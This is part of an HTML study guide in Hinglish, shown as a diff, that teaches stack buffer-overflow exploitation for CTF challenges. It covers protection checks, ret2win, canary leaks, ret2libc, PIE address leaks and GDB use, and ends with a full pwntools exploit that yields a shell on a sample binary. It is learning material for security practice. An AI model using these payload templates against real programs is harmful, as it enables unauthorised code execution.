+<tr><td><b>NX</b></td><td>Stack pe rakha code (shellcode) CHALEGA ya nahi</td><td>🔴 ON ho to apna shellcode stack pe nahi chala sakte — existing functions/ROP use karna padega</td></tr>
+<tr><td><b>PIE</b></td><td>Binary ka base-address har run pe RANDOM hoga ya FIXED</td><td>🔴 ON ho to pehle koi address "leak" karna padega, warna target-address pata hi nahi chalega</td></tr>
+</table>
+</div>
+</div>
+
+<div class="decision-box">
+<b>DECISION — yahi tera "router" hai:</b>
+<div class="branch"><b>Sab OFF (jaisa upar wala example)</b> → seedha <a href="#branchA">Branch A</a> pe jao, EASIEST case hai</div>
+<div class="branch"><b>Canary ON</b> → <a href="#branchB">Branch B</a> bhi follow karna (sath mein, ye अकेला nahi aata)</div>
+<div class="branch"><b>NX ON (bahut common, real-world mein almost hamesha)</b> → <a href="#branchC">Branch C</a></div>
+<div class="branch"><b>PIE ON</b> → <a href="#branchD">Branch D</a></div>
+<p>📌 Real binaries mein ye ek saath MULTIPLE ON hote hai (jaise NX+PIE dono) — tab dono branches ka combination follow karna padta hai. CTF ke easy-challenges mein zyadatar 1-2 hi ON milenge.</p>
+</div>
+
+</div>
+</details>
+
+<!-- ================= BRANCH A ================= -->
+<details class="card" id="branchA">
+<summary><span><span class="badge b-green">🟢 EASIEST</span>Branch A — Sabkuch OFF</span></summary>
+<div class="inner">
+
+<p>Jab Canary=OFF, NX=OFF, PIE=OFF — ye tera MiniDNS/ticket_desk jaisa "easy mode" hai. Poora flow:</p>
+
+<div class="step-box">
+<div class="step-label">1. OFFSET nikalo</div>
+<p>Source hai → manually gin le ya <code>offsetof()</code> se. Source NAHI hai → <code>cyclic(200)</code> bhejo, crash ke RIP/pattern se <code>cyclic_find()</code> se nikalo (pwntools-complete.html mein poora hai).</p>
+</div>
+
+<div class="step-box">
+<div class="step-label">2. TARGET address nikalo</div>
+<div class="branch"><b>Agar binary mein "win()"/"flag()" jaisa function pehle se hai</b> (bahut common CTF-pattern) → <code>nm</code>/<code>objdump</code>/<code>ELF()</code> se uska address nikal lo. Isko "ret2win" pattern kehte hai.</div>
+<div class="branch"><b>Agar koi win-function nahi hai</b> → apna shellcode (<code>shellcraft.sh()</code> pwntools mein) stack pe likho, uska address target bana lo (NX off hai isliye ye CHALEGA).</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">3. PAYLOAD banao aur bhejo</div>
+<pre>from pwn import *
+p = process('./chall')
+payload = b'A' * OFFSET + p64(TARGET_ADDR)
+p.sendline(payload)
+p.interactive()</pre>
+</div>
+
+<div class="attack-box"><b>🎯 "ret2win" naam isiliye:</b> Function jab <code>ret</code> chalata hai, wo stack se address uthata hai — humne wahan apna win-function ka address rakh diya, isliye <code>ret</code> seedha "win" function pe jump kar deta hai. Yahi sabse common easy-CTF pattern hai.</div>
+
+</div>
+</details>
+
+<!-- ================= BRANCH B ================= -->
+<details class="card" id="branchB">
+<summary><span><span class="badge b-yellow">🟡 Canary ON</span>Branch B — Stack Canary bypass</span></summary>
+<div class="inner">
+
+<div class="analogy-box"><b>Analogy:</b> Canary ek "tripwire" hai — function ki stack mein, return-address se THEEK pehle, ek RANDOM value rakhi jaati hai. Function khatam hone se pehle ye check karta hai "kya ye value abhi bhi wahi hai jo maine rakhi thi?" — agar badal gayi (matlab overflow hua), program turant crash kar deta hai (<code>*** stack smashing detected ***</code>).</div>
+
+<div class="step-box">
+<div class="step-label">Decision — Canary ON hone par 2 tareeke</div>
+<div class="branch"><b>1. Canary-VALUE pehle "leak" karo</b> — koi aur bug (format-string, info-leak) se canary ki exact value pata karo, phir payload mein EXACT wahi value rakho (taaki check pass ho jaaye), uske baad return-address overwrite karo.</div>
+<div class="branch"><b>2. Canary ke BAAD, saved-RBP ke baad hi overwrite shuru karo</b> — agar tujhe ek alag bug mile jo canary ko SKIP karke seedha return-address tak pahunch sake (jaise ek format-string bug jo stack ke bahar bhi likh sake) — kam common, advanced.</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">Payload ka SHAPE badal jaata hai</div>
+<pre># Sabkuch OFF wala payload:
+payload = b'A' * OFFSET + p64(TARGET_ADDR)
+
+# Canary ON wala payload (canary LEAK ho chuka maan ke):
+payload = b'A' * OFFSET + p64(leaked_canary) + b'B' * 8 + p64(TARGET_ADDR)
+#                          ^canary exact value  ^saved-RBP (junk se bhar do)</pre>
+<p>📌 <code>OFFSET</code> ab canary TAK ka hai (poore buffer tak nahi), phir canary (8 bytes), phir saved-RBP (8 bytes), TAB jaake return-address.</p>
+</div>
+
+</div>
+</details>
+
+<!-- ================= BRANCH C ================= -->
+<details class="card" id="branchC">
+<summary><span><span class="badge b-yellow">🟡 NX ON</span>Branch C — Shellcode nahi chalega, ROP/existing-function use karo</span></summary>
+<div class="inner">
+
+<div class="analogy-box"><b>Analogy:</b> NX (No-eXecute) ka matlab — stack ko "sirf DATA ke liye" mark kar diya gaya hai, CODE ke liye nahi. Tu wahan apna shellcode LIKH to sakta hai, par CPU usse CHALAYEGA nahi — jaise ek room mein "sirf baithne ke liye, khana banane ke liye nahi" likha ho.</div>
+
+<div class="step-box">
+<div class="step-label">Decision — NX ON hone par</div>
+<div class="branch"><b>Agar binary mein win()/system()-callable function hai</b> → Branch A jaisa hi (ret2win), kyunki tu EXISTING code call kar raha hai, NAYA code nahi likh raha — NX isko block nahi karta.</div>
+<div class="branch"><b>Agar nahi hai, par libc hai (ret2libc)</b> → <code>system("/bin/sh")</code> call karwao — <code>system</code> ka address + <code>"/bin/sh"</code> string ka address, dono libc mein already hai, tujhe sirf unka address nikalna hai aur stack sajana hai.</div>
+<div class="branch"><b>Agar complex control chahiye</b> → ROP-chain banao (<code>ropper</code>/<code>ROPgadget</code> se binary ke andar ke chhote code-pieces/"gadgets" jod ke) — abhi sirf naam-pehchaan, 🟡.</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">ret2libc ka basic payload-shape</div>
+<pre>payload = b'A'*OFFSET + p64(system_addr) + p64(exit_addr) + p64(binsh_addr)
+#                        ^call system()    ^system() ke baad  ^system() ka
+#                                           "return" yahan      argument
+#                                           jaaye (exit)         ("/bin/sh")</pre>
+<p>📌 Ye pattern isliye hai kyunki calling-convention mein 1st argument <code>rdi</code> mein chahiye hota, par stack-overflow se SEEDHA register control nahi hota — isliye ek "gadget" (<code>pop rdi; ret</code>) chahiye hota beech mein (advanced, abhi sirf concept samajh).</p>
+</div>
+
+</div>
+</details>
+
+<!-- ================= BRANCH D ================= -->
+<details class="card" id="branchD">
+<summary><span><span class="badge b-yellow">🟡 PIE ON</span>Branch D — Pehle address LEAK karo, tab exploit</span></summary>
+<div class="inner">
+
+<div class="analogy-box"><b>Analogy:</b> PIE ON matlab poora binary har run pe RANDOM jagah load hota hai (jaise ASLR, par poore binary ke liye, sirf libc ke liye nahi). Matlab jo address tune pehle <code>nm</code>/<code>objdump</code> se nikala, wo sirf "binary KE ANDAR, start-se-itni-door" (offset) hai — asli absolute address tabhi milega jab tujhe pata ho binary KAHAN load hua.</p></div>
+
+<div class="step-box">
+<div class="step-label">Decision — PIE ON hone par</div>
+<div class="branch"><b>Step 1 — koi EK address "leak" karo</b> (koi bug jo kisi pointer/address ko response mein print/return kar de — info-leak bug)</div>
+<div class="branch"><b>Step 2 — us leaked-address se binary ka BASE nikalo</b> — <code>base = leaked_addr - known_offset</code> (jaisa tune objdump mein dekha tha, har function ka FIXED offset binary-ke-andar hota hai, chahe PIE ON ho)</div>
+<div class="branch"><b>Step 3 — ab TARGET_ADDR = base + target_offset</b> — phir Branch A/B/C jaisa normal exploit chalao</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">Code-shape</div>
+<pre>leaked = u64(p.recvline().strip().ljust(8, b'\x00'))
+base = leaked - KNOWN_OFFSET     # KNOWN_OFFSET tune objdump se nikala tha
+target = base + TARGET_OFFSET
+payload = b'A'*OFFSET + p64(target)</pre>
+</div>
+
+</div>
+</details>
+
+<!-- ================= GDB ================= -->
+<details class="card" id="gdb">
+<summary><span><span class="badge b-red">🔴 MUST MASTER</span>GDB for CTF — command-by-command</span></summary>
+<div class="inner">
+
+<div class="step-box">
+<div class="step-label">1. OFFSET nikalna (bina source ke) — COMMAND</div>
+<pre>gdb ./chall
+(gdb) run
+# ab program ko cyclic(200) jaisa pattern do input mein
+(gdb) info registers rip</pre>
+<div class="step-label">OUTPUT</div>
+<pre>rip            0x6161616c          0x6161616c</pre>
+<div class="read-box"><b>READING:</b> <code>0x6161616c</code> — ye ASCII hai! <code>6c 61 61 61</code> = "laaa" (reverse order, little-endian). Matlab RIP mein tera cyclic-pattern ka EXACT ek chunk chala gaya.</div>
+<div class="decision-box"><b>DECISION:</b> Ab terminal mein <code>cyclic_find(0x6161616c)</code> chalao (pwntools import karke) — seedha OFFSET number milega. Isse aage manual-counting ki zaroorat nahi.</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">2. Crash ke time STACK dekhna — COMMAND</div>
+<pre>(gdb) x/20xg $rsp</pre>
+<div class="step-label">OUTPUT</div>
+<pre>0x7ffd1000:  0x6161616161616161  0x6261616161616161
+0x7ffd1010:  0x0000000000401196  0x0000000000000000</pre>
+<div class="read-box"><b>READING:</b> <code>x/20xg</code> = "20 QUADWORDS (8-byte chunks), HEX format, dikhao, $rsp (current stack-top) se shuru karke." Pehli do lines tera junk (<code>0x61..</code> = "aaaa...") hai, phir ek "real" address jaisa dikhne wala number (<code>0x401196</code>) — ye ya to saved-RBP hai ya return-address.</div>
+<div class="decision-box"><b>DECISION:</b> Agar <code>0x401196</code> jaisa number binary ke apne range (<code>0x400000-0x402000</code> jaisa) mein ho, ye LIKELY return-address hai — yahi wo jagah hai jahan tera <code>p64(TARGET_ADDR)</code> jaana chahiye payload mein.</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">3. Breakpoint lagake function-call se PEHLE rukna — COMMAND</div>
+<pre>(gdb) break *0x401234
+(gdb) run
+(gdb) info registers</pre>
+<div class="step-label">OUTPUT (registers)</div>
+<pre>rax  0x0       rbx  0x0
+rdi  0x404050  rsi  0x7ffd1100
+rip  0x401234</pre>
+<div class="read-box"><b>READING:</b> Breakpoint pe ruk gaya, ab saare registers "is exact moment" ki values dikha rahe hai — <code>rdi</code>/<code>rsi</code> mein jo bhi hai, wahi is call ke 1st/2nd ARGUMENTS hai (System V ABI, Assembly-mastery file mein cover kiya).</div>
+<div class="decision-box"><b>DECISION:</b> Agar verify karna hai "kya ye MERA payload hi pass ho raha hai target-function ko," <code>x/s $rsi</code> (string-format mein dekho) chala ke check kar — agar tera bheja hua data dikhe, confirm ho gaya "control yahan tak pahunch raha hai."</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">4. "did my exploit actually work" verify karna — COMMAND</div>
+<pre>(gdb) continue
+# ya pwntools se: p.interactive() ke baad "whoami"/"cat flag.txt" type karo</pre>
+<div class="decision-box"><b>DECISION — 4 outcomes (jo pehle bhi dekha tha):</b>
+<div class="branch"><b>Shell mila (<code>$</code> prompt)</b> → SUCCESS, ab <code>cat flag.txt</code> try karo</div>
+<div class="branch"><b>Segfault/crash phir se</b> → TARGET_ADDR ya OFFSET galat hai, dobara nikalo</div>
+<div class="branch"><b>Kuch nahi hua, program bas aage chalta raha</b> → Shayad control-flow hijack hua hi nahi, payload us jagah tak pahuncha hi nahi — pehle confirm karo offset sahi hai</div>
+<div class="branch"><b>Program hang ho gaya</b> → Infinite-loop mein phas gaya (shayad galat address pe jump hua jo wahi wapas call kar raha hai) — <code>Ctrl+C</code> karke <code>bt</code> (backtrace) dekho</div>
+</div>
+</div>
+
+</div>
+</details>
+
+<!-- ================= FULL SOLVE ================= -->
+<details class="card" id="fullsolve">
+<summary><span><span class="badge b-red">🔴 MUST MASTER</span>Poora worked-example — start se FLAG tak</span></summary>
+<div class="inner">
+
+<p>Ek chhota classic-pattern binary, Branch A (sab OFF) jaisa — poora flow dikhane ke liye.</p>
+
+<div class="step-box">
+<div class="step-label">0. checksec</div>
+<pre>$ checksec --file=./vuln
+RELRO: Partial   Canary: No   NX: disabled   PIE: No</pre>
+<div class="decision-box">Sab OFF → Branch A follow karo.</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">1. nm se suspicious functions dhundo</div>
+<pre>$ nm vuln | grep " T "
+0000000000401136 T main
+0000000000401196 T win
+0000000000401216 T vuln_func</pre>
+<div class="read-box"><b>READING:</b> <code>win</code> naam ka function hai — ye CLASSIC CTF-signal hai "mujhe call karo." <code>vuln_func</code> naam se hi "vulnerable" lag raha — yahi bug hoga.</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">2. objdump se vuln_func dekho</div>
+<pre>$ objdump -d --disassemble=vuln_func -M intel vuln
+...
+  call gets@plt
+...</pre>
+<div class="attack-box"><b>🎯 <code>gets()</code> dikhte hi confirm:</b> <code>gets</code> ek bahut classic dangerous-function hai — koi size-limit LETA hi nahi, jitna bhi input do, utna copy kar deta hai. 100% buffer-overflow confirmed.</div>
+</div>
+
+<div class="step-box">
+<div class="step-label">3. OFFSET nikalo (cyclic se, GDB mein crash karke)</div>
+<pre>$ python3 -c "from pwn import *; print(cyclic(200))"
+# ye input do program ko, GDB mein crash karao, RIP dekho, cyclic_find() chalao
+# maan lo mila: OFFSET = 40</pre>
+</div>
+
+<div class="step-box">
+<div class="step-label">4. win() ka address nikalo</div>
+<pre>$ nm vuln | grep win
+0000000000401196 T win</pre>
+</div>
+
+<div class="step-box">
+<div class="step-label">5. Exploit likho</div>
+<pre>from pwn import *
+
+p = process('./vuln')
+
+OFFSET = 40
+WIN_ADDR = 0x401196
+
+payload = b'A' * OFFSET + p64(WIN_ADDR)
+
+p.sendline(payload)
+p.interactive()</pre>
+</div>
+
+<div class="step-box">
+<div class="step-label">6. Chalao aur verify karo</div>
+<pre>$ python3 exploit.py
+[+] Starting local process './vuln'
+$ cat flag.txt
+picoCTF{...}</pre>
+<div class="decision-box"><b>DECISION:</b> Shell mila (<code>$</code> prompt dikha) → SUCCESS. Ab normal shell-command (<code>cat flag.txt</code>, <code>ls</code>) chala ke flag nikal lo.</div>
+</div>
+
+<div class="read-box"><b>🔴 Yahi EXACT flow hai jo tu har naye "sabkuch-off" CTF pe repeat karega:</b> checksec → nm (suspicious-function + dangerous-call dhundo) → objdump (confirm) → offset (cyclic) → target-address (nm/ELF) → payload → run → verify. Jaise-jaise protections ON milenge, bas Branch B/C/D ka corresponding extra-step add hoga isi flow mein.</div>
+
+</div>
+</details>
+
+<!-- ================= CHECKLIST ================= -->
+<details class="card" id="checklist">
+<summary><span><span class="badge b-white">⚪ QUICK-REFERENCE</span>Master checklist</span></summary>
+<div class="inner">
+
+<pre>[ ] checksec chalao                      -> decide karo Branch A/B/C/D
+[ ] nm se function-names dekho            -> suspicious naam (win/flag/backdoor) dhundo
+[ ] objdump se dangerous-calls dhundo      -> gets/strcpy/system/bina-bounds-check copy-loop
+[ ] OFFSET nikalo                          -> source se ya cyclic() se
+[ ] TARGET address nikalo                  -> nm/ELF() se, ya PIE ON hai to pehle leak
+[ ] Canary ON? -> Branch B extra-step add karo
+[ ] NX ON?     -> Branch C extra-step add karo (ret2win/ret2libc/ROP)
+[ ] PIE ON?    -> Branch D extra-step add karo (leak-first)
+[ ] Payload likho (formula: junk*OFFSET + extras + p64(TARGET))
+[ ] Local pe test karo (process())
+[ ] Kaam kare to remote pe try karo (remote())
+[ ] Flag nikalo</pre>
+
+</div>
+</details>
+
+</body>
+</html>
